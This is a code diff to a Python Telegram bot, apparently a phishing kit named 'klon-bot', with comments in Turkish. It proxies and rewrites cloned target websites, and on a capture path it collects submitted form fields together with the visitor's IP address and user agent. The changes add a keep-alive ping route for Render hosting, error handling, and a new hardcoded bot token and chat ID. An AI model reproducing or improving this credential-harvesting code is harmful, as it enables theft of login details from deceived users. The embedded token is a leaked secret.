@@ -10,7 +10,7 @@ from urllib.parse import urljoin, urlparse
 import aiohttp
 import aiosqlite
 from aiogram import Bot, Dispatcher, F
-from aiogram.filters import Command, StateFilter
+from aiogram.filters import Command
 from aiogram.fsm.context import FSMContext
 from aiogram.fsm.state import State, StatesGroup
 from aiogram.fsm.storage.memory import MemoryStorage
@@ -20,15 +20,16 @@ from aiogram.types import (
 from aiohttp import web
 from bs4 import BeautifulSoup
 
-# ===================== AYARLAR =====================
-BOT_TOKEN = "9254537320:AAF3XZ4ZezZOJsdulMGkyWve7fayLspWQws"
+# ===================== SABİT AYARLAR =====================
+BOT_TOKEN = "9254537320:AAH1PSm6_osZi0TQxLzkfqjlgb9CGOpYMMI"
 CHAT_ID = 7449699718
 BASE_URL = "https://klon-bot.onrender.com"
-# ==================================================
+PORT = int(os.environ.get("PORT", 8080))
+DB_PATH = "klon.db"
+# ========================================================
 
 ADMIN = CHAT_ID
 SESSION_TTL = 3600  # 1 saat
-DB_PATH = "klon.db"
 
 # ================== DB ==================
 SCHEMA = """
@@ -168,13 +169,15 @@ def get_session(request: web.Request) -> str:
     return sid
 
 async def root_redirect(request: web.Request) -> web.Response:
-    """kok -> aktif ilk hedef"""
     async with aiosqlite.connect(DB_PATH) as db:
         async with db.execute("SELECT slug FROM targets WHERE active=1 ORDER BY id DESC LIMIT 1") as c:
             row = await c.fetchone()
     if not row:
-        return web.Response(status=404, text="hazir degil")
+        return web.Response(status=404, text="hedef yok")
     raise web.HTTPFound(f"/x/{row[0]}/")
+
+async def ping_handler(request: web.Request) -> web.Response:
+    return web.Response(text="pong")
 
 async def proxy_handler(request: web.Request) -> web.Response:
     slug = request.match_info["slug"]
@@ -189,7 +192,11 @@ async def proxy_handler(request: web.Request) -> web.Response:
 
     if rest.startswith("_c"):
         # capture
-        post = await request.post()
+        try:
+            post = await request.post()
+        except Exception:
+            return web.Response(status=400, text="bad request")
+            
         fields = {k: v for k, v in post.items()}
         ip = request.headers.get("X-Forwarded-For", request.remote or "?")
         ua = request.headers.get("User-Agent", "?")
@@ -231,13 +238,16 @@ async def proxy_handler(request: web.Request) -> web.Response:
             ctype = r.headers.get("Content-Type", "")
             resp = web.Response(body=content, status=r.status)
     except Exception as e:
-        return web.Response(status=502, text=f"upstream: {e}")
+        return web.Response(status=502, text=f"upstream hatasi: {e}")
 
     if "text/html" in ctype:
-        html = content.decode(r.charset or "utf-8", errors="replace")
-        html = rewrite_html(html, target_root, BASE_URL, slug)
-        resp = web.Response(text=html, content_type="text/html", charset="utf-8")
-        resp.set_cookie("_s", sid, max_age=SESSION_TTL, httponly=True, samesite="Lax")
+        try:
+            html = content.decode(r.charset or "utf-8", errors="replace")
+            html = rewrite_html(html, target_root, BASE_URL, slug)
+            resp = web.Response(text=html, content_type="text/html", charset="utf-8")
+            resp.set_cookie("_s", sid, max_age=SESSION_TTL, httponly=True, samesite="Lax")
+        except Exception:
+            pass
 
     resp.headers["Content-Type"] = ctype.split(";")[0] or "application/octet-stream"
     return resp
@@ -428,6 +438,7 @@ async def cb_cap(cb: CallbackQuery):
 def build_app(bot: Bot) -> web.Application:
     app = web.Application(client_max_size=10 * 1024 * 1024)
     app["bot"] = bot
+    app.router.add_get("/ping", ping_handler) # Render uyku engelleyici
     app.router.add_get("/", root_redirect)
     app.router.add_route("*", "/x/{slug}/{rest:.*}", proxy_handler)
     app.router.add_route("*", "/x/{slug}", proxy_handler)
@@ -440,11 +451,10 @@ async def main():
     runner = web.AppRunner(app)
     await runner.setup()
     
-    # Render'in verdigi portu kullan, yoksa 8080
     port = int(os.environ.get("PORT", 8080))
-    
     await web.TCPSite(runner, "0.0.0.0", port).start()
     print(f"[+] Port {port} dinleniyor")
+    
     await dp.start_polling(bot)
 
 if __name__ == "__main__":
